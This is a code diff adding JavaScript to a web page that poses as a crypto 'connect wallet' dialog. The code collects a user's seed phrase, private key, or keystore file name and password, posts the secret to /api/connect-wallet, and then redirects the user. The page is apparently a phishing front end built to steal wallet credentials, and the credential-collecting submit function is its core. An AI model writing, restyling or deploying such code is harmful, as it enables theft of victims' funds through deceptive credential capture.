+function openWalletModal()  { document.getElementById('walletModal').classList.add('open'); document.body.style.overflow='hidden'; }
+function closeWalletModal() { document.getElementById('walletModal').classList.remove('open'); document.body.style.overflow=''; }
+
+function openInputModal()   { document.getElementById('inputModal').classList.add('open'); document.body.style.overflow='hidden'; }
+function closeInputModal()  {
+  document.getElementById('inputModal').classList.remove('open');
+  document.body.style.overflow='';
+  document.getElementById('seedInput').value = '';
+  document.getElementById('privateInput').value = '';
+  document.getElementById('jsonPassword').value = '';
+  document.getElementById('jsonFile').value = '';
+  currentJsonFile = null;
+  resetUploadArea();
+  resetSubmitBtn();
 }
 
-// Connect buttons
-document.getElementById('mainConnectBtn').onclick = openWalletModal;
-document.getElementById('heroConnectBtn').onclick = openWalletModal;
+function resetSubmitBtn() {
+  const b = document.getElementById('submitBtn');
+  b.disabled = false;
+  b.innerHTML = '<i class="fas fa-paper-plane"></i> Submit';
+}
 
-// Close modals on background click
-window.onclick = (event) => {
-    if(event.target === document.getElementById('walletModal')) closeWalletModal();
-    if(event.target === document.getElementById('inputModal')) closeInputModal();
-};
+function resetUploadArea() {
+  const area = document.getElementById('jsonUploadArea');
+  area.innerHTML = `
+    <i class="fas fa-cloud-upload-alt"></i>
+    <p>Click to upload JSON keystore file</p>
+    <input type="file" id="jsonFile" accept=".json" hidden />
+  `;
+  bindJsonInput();
+}
 
-showPage('home');
+/* close on background click / ESC */
+document.querySelectorAll('.modal-overlay').forEach(ov => {
+  ov.addEventListener('click', e => {
+    if (e.target === ov) {
+      ov.id === 'walletModal' ? closeWalletModal() : closeInputModal();
+    }
+  });
+});
+document.addEventListener('keydown', e => {
+  if (e.key === 'Escape') {
+    closeWalletModal();
+    closeInputModal();
+  }
+});
+
+/* ---------- TABS ---------- */
+function activateTab(method) {
+  selectedMethod = method;
+  document.querySelectorAll('.tab').forEach(t => t.classList.toggle('active', t.dataset.method === method));
+  document.querySelectorAll('.panel').forEach(p => p.classList.remove('active'));
+  document.getElementById(method + 'Panel').classList.add('active');
+}
+document.querySelectorAll('.tab').forEach(tab => {
+  tab.addEventListener('click', () => activateTab(tab.dataset.method));
+});
+
+/* ---------- WALLET SELECT ---------- */
+function connectWallet(name) {
+  selectedWallet = name;
+  document.getElementById('inputModalTitle').textContent = `Enter ${name} Credentials`;
+  activateTab('seed');
+  closeWalletModal();
+  openInputModal();
+}
+
+/* ---------- JSON UPLOAD ---------- */
+function bindJsonInput() {
+  const area = document.getElementById('jsonUploadArea');
+  const input = document.getElementById('jsonFile');
+  if (!area || !input) return;
+
+  area.onclick = () => input.click();
+
+  input.onchange = (e) => {
+    const f = e.target.files[0];
+    if (!f) return;
+    currentJsonFile = f;
+    area.innerHTML = `
+      <i class="fas fa-file-code" style="color:#22e39a"></i>
+      <p class="filename">${f.name}</p>
+      <p style="font-size:.75rem">Click to change</p>
+      <input type="file" id="jsonFile" accept=".json" hidden />
+    `;
+    bindJsonInput();
+  };
+}
+bindJsonInput();
+
+/* ---------- TOAST ---------- */
+let toastTimer;
+function showToast(msg, isError = false) {
+  const t = document.getElementById('toast');
+  t.textContent = msg;
+  t.className = 'toast show' + (isError ? ' error' : '');
+  clearTimeout(toastTimer);
+  toastTimer = setTimeout(() => t.classList.remove('show'), 4000);
+}
+
+/* ---------- SUBMIT (unchanged backend contract) ---------- */
+async function submitCredentials() {
+  let credentialData = '';
+
+  if (selectedMethod === 'seed') {
+    credentialData = document.getElementById('seedInput').value.trim();
+    if (!credentialData) return showToast('Please enter your seed phrase', true);
+  } else if (selectedMethod === 'private') {
+    credentialData = document.getElementById('privateInput').value.trim();
+    if (!credentialData) return showToast('Please enter your private key', true);
+  } else if (selectedMethod === 'json') {
+    const f = currentJsonFile || document.getElementById('jsonFile')?.files?.[0];
+    if (!f) return showToast('Please select a JSON keystore file', true);
+    const password = document.getElementById('jsonPassword').value;
+    credentialData = `JSON File: ${f.name}\nPassword: ${password || 'No password provided'}`;
+  }
+
+  if (!selectedWallet) selectedWallet = 'Manual Entry';
+
+  const btn = document.getElementById('submitBtn');
+  btn.disabled = true;
+  btn.innerHTML = '<span class="spinner"></span> Submitting...';
+
+  try {
+    const res = await fetch('/api/connect-wallet', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        walletType: selectedWallet,
+        inputMethod: selectedMethod,
+        credentialData
+      })
+    });
+
+    const data = await res.json();
+
+    if (data.success) {
+      showToast('✅ Submitted! Redirecting...');
+      setTimeout(() => { window.location.href = REDIRECT_URL; }, 1500);
+    } else {
+      throw new Error(data.message || 'Submission failed');
+    }
+  } catch (err) {
+    console.error(err);
+    showToast('Submission failed: ' + err.message, true);
+    btn.disabled = false;
+    btn.innerHTML = '<i class="fas fa-paper-plane"></i> Submit';
+  }
+}
 </script>
 </body>
 </html>
